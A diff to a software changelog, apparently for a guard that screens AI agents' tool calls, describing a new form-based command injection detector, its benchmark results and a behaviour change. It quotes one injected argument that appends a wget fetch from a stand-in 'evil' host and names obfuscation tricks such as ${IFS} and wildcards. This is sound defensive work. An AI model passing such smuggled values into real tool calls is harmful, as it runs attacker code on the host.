@@ -5,6 +5,16 @@ Cigua follows [Semantic Versioning](https://semver.org/) from its first release.
 
 ## [Unreleased]
 
+### Changed (a command injection is recognised by its form; coraza-crs 0.11.0, 2026-12-29)
+
+- A value that ends a command line and adds a command is `CG-CODE-001` whatever program it names, also in a tool call, where `{"host": "127.0.0.1; wget http://evil/x"}` passed before: `plugins/coraza-detector/detector/shellform.go` reads separators, substitutions and line breaks in every quoting, under percent codes and string escapes, and names hidden by quotes, `${IFS}`, braces, wildcards or a slice of a variable ([ADR-0090](docs/adr/0090-command-injection-by-form.md)). It replaces the pattern of 0.10.0. Arguments declared as a command or a program, and the text of a file, are not read by it.
+- On 180 published command injection flaws that nothing here had seen, sent as tool calls, the guard blocks 127 of 179 (70.9%, 98 before); on the injection strings of FuzzDB's held-out half 36 of 45 (20 before). The whole FuzzDB half, most of it bare program names, goes from 105 to 116 of 499. On 738 ordinary values with shell characters the new reader reports 5 ([report](bench/reports/2026-12-29-external-suites.md#round-3-command-injection-by-its-form-coraza-crs-0110)).
+- **Behaviour change:** a whole command line in an argument with a neutral name (`value`, `step`) is now blocked. Name the argument `command`, or set `CG-CODE-001` to `flag` for that tool.
+
+### Added (command injection suites)
+
+- Suites `nuclei-cmdi-dev` and `-held` and `arg-values-dev` and `-held`, built by `hack/bench/pinned_files.py` from files pinned one by one; `hack/bench/cmdi_parts.py` cuts FuzzDB's list by the kind of row.
+
 ### Changed (roadmap: flow control has a release bar)
 
 - The first release is held for approval cards that explain a hold (B311), two bypass tests (B679, B680), a decision on tool definition drift (B697) and an incident-based measurement of protection and of the cost to ordinary work (B700), on the local reverse-proxy path first. The release gate is fixed in `docs/roadmap.md` before any tuning.
